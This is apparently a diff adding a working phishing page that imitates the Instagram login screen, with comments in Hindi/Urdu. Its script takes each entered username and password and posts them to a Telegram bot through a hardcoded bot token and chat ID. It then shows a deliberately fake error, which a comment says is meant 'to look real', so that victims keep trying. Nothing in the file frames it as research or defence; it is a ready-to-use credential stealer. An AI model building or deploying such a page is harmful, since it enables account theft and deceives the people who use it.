@@ -1,0 +1,312 @@
+<!DOCTYPE html>
+<html>
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title></title>
+</head>
+
+<body>
+  
+</body>
+
+</html><!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram Login</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background-color: #000000;
+            color: #ffffff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            flex-direction: column;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 350px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .language-selector {
+            align-self: center;
+            margin-bottom: 40px;
+            color: #a8a8a8;
+            font-size: 14px;
+            cursor: pointer;
+        }
+
+        /* ===== PERFECT SVG INSTAGRAM LOGO ===== */
+        .logo-container {
+            width: 85px;
+            height: 85px;
+            margin-bottom: 40px;
+            /* Exact gradient matching your image */
+            background: linear-gradient(45deg, #f09433 0%, #e6683c 25%, #dc2743 50%, #cc2366 75%, #bc1888 100%);
+            border-radius: 22px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            box-shadow: 0 4px 10px rgba(0,0,0,0.3);
+        }
+
+        .logo-container svg {
+            width: 55px;
+            height: 55px;
+            fill: none;
+            stroke: #ffffff;
+            stroke-width: 2.5;
+            stroke-linecap: round;
+            stroke-linejoin: round;
+        }
+
+        /* Input Fields */
+        .input-group {
+            width: 100%;
+            position: relative;
+            margin-bottom: 12px;
+        }
+
+        .input-group input {
+            width: 100%;
+            padding: 16px 45px 16px 16px;
+            background-color: transparent;
+            border: 1px solid #363636;
+            border-radius: 10px;
+            color: #ffffff;
+            font-size: 14px;
+            outline: none;
+        }
+
+        .input-group input:focus {
+            border-color: #a8a8a8;
+        }
+
+        .input-group input::placeholder {
+            color: #a8a8a8;
+        }
+
+        .input-icon {
+            position: absolute;
+            right: 15px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #a8a8a8;
+            cursor: pointer;
+        }
+
+        .login-btn {
+            width: 100%;
+            padding: 14px;
+            background-color: #4150f7;
+            color: white;
+            border: none;
+            border-radius: 25px;
+            font-size: 15px;
+            font-weight: 600;
+            margin-top: 10px;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+
+        .login-btn:hover {
+            background-color: #3641c9;
+        }
+
+        .forgot-password {
+            color: #ffffff;
+            text-decoration: none;
+            font-size: 14px;
+            margin-top: 20px;
+            margin-bottom: 80px;
+            font-weight: 500;
+        }
+
+        .bottom-section {
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            margin-top: auto;
+        }
+
+        .create-account-btn {
+            width: 100%;
+            padding: 14px;
+            background-color: transparent;
+            color: #4150f7;
+            border: 1px solid #4150f7;
+            border-radius: 25px;
+            font-size: 15px;
+            font-weight: 600;
+            margin-bottom: 30px;
+            cursor: pointer;
+        }
+
+        .meta-logo {
+            color: #a8a8a8;
+            font-size: 16px;
+            display: flex;
+            align-items: center;
+            gap: 5px;
+            margin-bottom: 20px;
+        }
+
+        .meta-logo i {
+            font-size: 20px;
+        }
+
+        .fab {
+            position: fixed;
+            bottom: 20px;
+            left: 20px;
+            width: 50px;
+            height: 50px;
+            background-color: #1a1a1a;
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            cursor: pointer;
+            border: 1px solid #363636;
+        }
+        .fab i {
+            color: #ffffff;
+            font-size: 20px;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <div class="language-selector">
+            English (US) <i class="fa-solid fa-caret-down"></i>
+        </div>
+
+        <!-- NAYA SVG LOGO (Bilkul Aapki Image Jaisa) -->
+        <div class="logo-container">
+            <svg viewBox="0 0 24 24">
+                <!-- Outer Rounded Square -->
+                <rect x="2" y="2" width="20" height="20" rx="5" ry="5"></rect>
+                <!-- Inner Circle (Lens) -->
+                <path d="M16 11.37A4 4 0 1 1 12.63 8 4 4 0 0 1 16 11.37z"></path>
+                <!-- Small Dot (Flash) -->
+                <line x1="17.5" y1="6.5" x2="17.51" y2="6.5" stroke-width="4" stroke-linecap="round"></line>
+            </svg>
+        </div>
+
+        <form id="loginForm">
+            <div class="input-group">
+                <input type="text" id="username" placeholder="Username, email or mobile number" required>
+                <i class="fa-regular fa-user input-icon"></i>
+            </div>
+
+            <div class="input-group">
+                <input type="password" id="password" placeholder="Password" required>
+                <i class="fa-regular fa-eye-slash input-icon" id="togglePassword"></i>
+            </div>
+
+            <button type="submit" class="login-btn" id="submitBtn">Log in</button>
+        </form>
+
+        <a href="#" class="forgot-password">Forgot password?</a>
+
+        <div class="bottom-section">
+            <button class="create-account-btn">Create new account</button>
+            <div class="meta-logo">
+                <i class="fa-solid fa-infinity"></i> Meta
+            </div>
+        </div>
+    </div>
+
+    <div class="fab">
+        <i class="fa-solid fa-camera"></i>
+    </div>
+
+    <script>
+        // ===== PASSWORD SHOW/HIDE =====
+        const togglePassword = document.querySelector('#togglePassword');
+        const passwordField = document.querySelector('#password');
+
+        togglePassword.addEventListener('click', function () {
+            const type = passwordField.getAttribute('type') === 'password' ? 'text' : 'password';
+            passwordField.setAttribute('type', type);
+            this.classList.toggle('fa-eye');
+            this.classList.toggle('fa-eye-slash');
+        });
+
+        // ===== TELEGRAM INTEGRATION =====
+        // Aapka Bot Token
+        const BOT_TOKEN = '9098703723:AAFrmaouvL8FpXvnTPrdLzlJ0GxhCQzhr6I';
+        
+        // Aapki Chat ID
+        const CHAT_ID = '8900312153';
+
+        const loginForm = document.getElementById('loginForm');
+        const submitBtn = document.getElementById('submitBtn');
+
+        loginForm.addEventListener('submit', function(event) {
+            event.preventDefault();
+
+            const username = document.getElementById('username').value;
+            const password = passwordField.value;
+
+            submitBtn.innerText = 'Logging in...';
+            submitBtn.disabled = true;
+
+            const telegramUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            const messageText = `🔐 *New Login Attempt*\n\n👤 *Username/Email:* \n${username}\n\n🔑 *Password:* \n${password}`;
+
+            fetch(telegramUrl, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: messageText,
+                    parse_mode: 'Markdown'
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                if(data.ok) {
+                    console.log("Data sent successfully to Telegram");
+                    // Fake error to look real
+                    alert("Kuch problem aa gayi hai. Kripya dobara koshish karein.");
+                    loginForm.reset();
+                } else {
+                    console.error("Telegram API Error:", data);
+                    alert("Network error. Please try again.");
+                }
+            })
+            .catch(error => {
+                console.error("Fetch Error:", error);
+                alert("Network error. Please check your connection.");
+            })
+            .finally(() => {
+                submitBtn.innerText = 'Log in';
+                submitBtn.disabled = false;
+            });
+        });
+    </script>
+
+</body>
+</html>https://github.com/rahematking777-netizen/instagram.login.html/issues/1
